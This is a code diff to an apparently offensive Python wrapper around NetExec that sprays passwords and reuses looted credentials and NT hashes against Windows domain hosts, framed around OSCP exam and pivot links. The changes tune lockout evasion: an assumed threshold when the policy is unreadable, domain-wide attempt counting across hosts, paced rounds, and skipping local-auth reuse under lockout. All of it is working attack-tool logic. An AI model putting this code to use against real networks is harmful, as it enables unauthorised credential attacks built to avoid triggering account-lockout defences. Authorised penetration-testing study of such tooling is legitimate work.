@@ -193,7 +193,8 @@ CAL_ABS_CEIL             = 5.0   # absolute p95 ceiling, seconds
 CAL_BASE_SAMPLES         = 3     # sequential connects for the baseline RTT
 LOCKOUT_SAFE_MARGIN      = 1     # stay this many attempts below the lockout threshold
 LOCKOUT_DEFAULT_WINDOW   = 30    # minutes to assume when a policy is read but its window isn't
-CONSERVATIVE_SPRAY_DELAY = 1     # seconds between rounds when the policy can't be read
+CONSERVATIVE_SPRAY_DELAY = 1     # floor between rounds when the policy can't be read
+CONSERVATIVE_ASSUMED_THRESHOLD = 3  # lockout threshold to assume when the policy is unreadable
 NMAP_SPRAY_QUICK_TOP     = 5000  # spray's default nmap depth (top-N); hit hosts upgrade to full
 WORDLIST                 = "/usr/share/wordlists/rockyou.txt"
 HOME                     = os.path.expanduser("~")   # for RDP /drive share, not hardcoded
@@ -1229,6 +1230,11 @@ class NxcPlus:
         self._user_spray_delay   = spray_delay
         self._policy_known       = False
         self._policy_attempts    = 0
+        # True once a *real* lockout is pacing the spray (threshold > 0, or the
+        # policy was unreadable so we assume one). Stays False on OSCP links
+        # (tun0 / pivot) and when the policy says no lockout, so the no-lockout
+        # paths — reuse fan-out included — run unthrottled.
+        self._lockout_active     = False
         # One shared, cached discovery pass (host -> open nxc protocols). The
         # calibration, the lockout pre-flight and the spray all read it, so a
         # lossy tunnel can't make them disagree about which hosts are up.
@@ -2159,8 +2165,12 @@ class NxcPlus:
             m = re.search(r"Account Lockout Threshold:\s*(\S+)", raw, re.I)
             if m:
                 v = m.group(1).strip().lower()
+                # A recognised "off" word is 0 (no lockout); a value with digits
+                # is that number; anything else that matched the line (e.g. "N/A"
+                # on an odd DC/nxc build) is UNKNOWN, not "no lockout" — return
+                # None so the caller stays conservative instead of going full-speed.
                 thr = 0 if v in ("none", "0", "disabled", "") else \
-                      (int(re.sub(r"\D", "", v)) if re.search(r"\d", v) else 0)
+                      (int(re.sub(r"\D", "", v)) if re.search(r"\d", v) else None)
             # Observation window appears under a few names across nxc/DC versions.
             m = re.search(r"(?:Reset Account Lockout Counter|Account Lockout "
                           r"(?:Observation )?Window)[^:]*:\s*(.+)", raw, re.I)
@@ -2193,6 +2203,7 @@ class NxcPlus:
             self.spray = True
             self.spray_delay = 0
             self._policy_known = True      # no lockout here: skip the pre-flight read + re-check
+            self._lockout_active = False   # OSCP link: no lockout, so no paced mode
             if not self.quiet:
                 where = "exam VPN (tun0)" if dev == "tun0" else f"pivot tunnel ({dev})"
                 print_info("[*]", f"{where} — no lockout (OSCP); fast spray, no delay, "
@@ -2256,41 +2267,70 @@ class NxcPlus:
                 break   # got a policy
 
         if thr is None:
-            self.spray = True
-            self.spray_delay = max(self._user_spray_delay, CONSERVATIVE_SPRAY_DELAY)
-            print_info("[!]", "could not read password policy — assuming lockout; "
-                              f"spray mode, {self.spray_delay}s between rounds. Will "
-                              "re-check on the first valid cred (--no-ad to skip).")
+            # Unreadable means we know the least, so pace as if a tight lockout
+            # were in force — single-proto + a host-aware, window-sized delay via
+            # the shared sizer — not a flat 1s that does nothing against a
+            # minutes-long lockout window. The first valid cred re-reads the real
+            # policy and relaxes (or tightens) from here.
+            note = self._size_spray_cadence(
+                CONSERVATIVE_ASSUMED_THRESHOLD, None, max(1, len(self.creds)))
+            self.spray_delay = max(self.spray_delay, CONSERVATIVE_SPRAY_DELAY)
+            print_info("[!]", "could not read password policy — assuming lockout "
+                              f"(threshold ~{CONSERVATIVE_ASSUMED_THRESHOLD}; {note}). "
+                              "Will re-check on the first valid cred (--no-ad to skip).")
             return   # _policy_known stays False: re-check once a cred lands
 
         self._policy_known = True
         if thr == 0:
+            self._lockout_active = False
             print_info("[+]", "no lockout policy — running fast parallel mode")
             return
 
         note = self._size_spray_cadence(thr, win, max(1, len(self.creds)))
         print_info("[+]", f"lockout detected ({note}) — spray mode")
 
+    def _dom_host_count(self) -> int:
+        """How many live hosts a domain credential is authenticated against in
+        one round. A domain account's badPwdCount is domain-wide, so every such
+        host in a round counts toward the SAME lockout: the per-round cost is
+        per-protocol x this, not per-protocol alone. Local-auth attempts hit each
+        host's own SAM counter and don't aggregate, so they're not counted here.
+        Falls back to 1 before discovery has run (single-host assumption)."""
+        alive = getattr(self, "_alive", None) or {}
+        n = sum(1 for protos in alive.values()
+                if any(p in WINDOWS_PROTOS for p in protos))
+        return max(1, n)
+
     def _size_spray_cadence(self, thr: int, win: int | None, rounds: int) -> str:
         """Enable spray and size the round cadence to a lockout policy for
         `rounds` remaining credential rounds. Sets spray / spray_delay /
-        single-proto and returns a human-readable note. Never paces below the
-        delay the user asked for. Shared by the pre-flight and the mid-spray
-        re-check so both reason about lockout identically."""
+        single-proto / _lockout_active and returns a human-readable note. Never
+        paces below the delay the user asked for. Shared by the pre-flight and
+        the mid-spray re-check so both reason about lockout identically."""
         import math
         self.spray = True
+        self._lockout_active = True
         window  = win or LOCKOUT_DEFAULT_WINDOW
         allowed = max(1, thr - LOCKOUT_SAFE_MARGIN)
         ad_open = [p for p in self.protocols if p in WINDOWS_PROTOS]
-        per_round = max(1, len(ad_open))
-        if per_round > allowed:
-            # One round against every open AD protocol would already blow the
-            # threshold — test creds on a single protocol per round instead.
+        per_proto = max(1, len(ad_open))
+        # A round sprays one cred across EVERY live host, and for a domain account
+        # those attempts all land on the same domain-wide badPwdCount. So the real
+        # per-account cost of a round is per_proto x live-hosts, not per_proto —
+        # ignoring the host factor is what let a multi-host /24 spray lock an
+        # account while the pacing still reported "safe".
+        dom_hosts = self._dom_host_count()
+        if per_proto * dom_hosts > allowed:
+            # Full multi-proto cost blows the budget — drop to one protocol per
+            # round (the cheapest lever). The round still sprays every host, so
+            # the cost floor is dom_hosts attempts; it can't go below that here.
             self._spray_single_proto = True
             self._primary_proto = "smb" if "smb" in ad_open else (ad_open[0] if ad_open else "smb")
-            per_round = 1
+            per_round = dom_hosts
         else:
             self._spray_single_proto = False
+            per_round = per_proto * dom_hosts
+        unsafe = per_round > allowed   # even a single round exceeds the budget
         rounds_per_window = max(1, allowed // per_round)
         delay = 0 if rounds <= rounds_per_window else \
             int(math.ceil(window * 60 / rounds_per_window))
@@ -2299,10 +2339,17 @@ class NxcPlus:
         detail = (f"threshold {thr}, window {window}m" if win
                   else f"threshold {thr}, window ~{window}m (assumed)")
         note = detail
+        if dom_hosts > 1:
+            note += f", {dom_hosts} domain hosts/round"
         if self._spray_single_proto:
             note += f", 1 proto/round ({self._primary_proto})"
         note += (f", {self.spray_delay}s between rounds" if self.spray_delay
                  else ", no delay needed")
+        if unsafe:
+            note += (f" — WARNING: one round costs {per_round} attempts/account > "
+                     f"{allowed} safe; a multi-host domain spray can't be paced "
+                     f"lockout-safe at threshold {thr} (spray one host at a time, "
+                     f"or --no-ad if this link has no lockout)")
         return note
 
     def _recheck_policy_with_cred(self, s: "Success", host: str, rounds_left: int) -> None:
@@ -2336,6 +2383,7 @@ class NxcPlus:
         if thr == 0:
             self.spray_delay = self._user_spray_delay
             self._spray_single_proto = False
+            self._lockout_active = False
             print_info("[+]", f"policy via {s.user}: no lockout — dropping delay "
                               f"{old}s→{self.spray_delay}s, full speed for the rest")
         else:
@@ -3420,9 +3468,19 @@ class NxcPlus:
             with self._progress_lock:
                 self._phase = f"reuse: {user}"
                 self._redraw()
-            scopes = [["--local-auth"]]
+            # Blind --local-auth reuse tries a looted cred against every host's
+            # local SAM; a miss is a failed attempt on that host's local account,
+            # which can trip a *local* lockout. Skip it only when a real lockout
+            # is pacing the run (never on OSCP links, where _lockout_active is
+            # False, so the pivot engine is unchanged there). Domain reuse stays:
+            # a valid domain cred authenticating doesn't raise badPwdCount.
+            scopes = []
+            if not self._lockout_active:
+                scopes.append(["--local-auth"])
             if domain:
                 scopes.append(["-d", domain])
+            if not scopes:
+                continue
             for scope in scopes:
                 cmd = ["nxc", "smb", *ips, "-u", user]
                 cmd += (["-H", secret] if kind == "nt" else ["-p", secret])
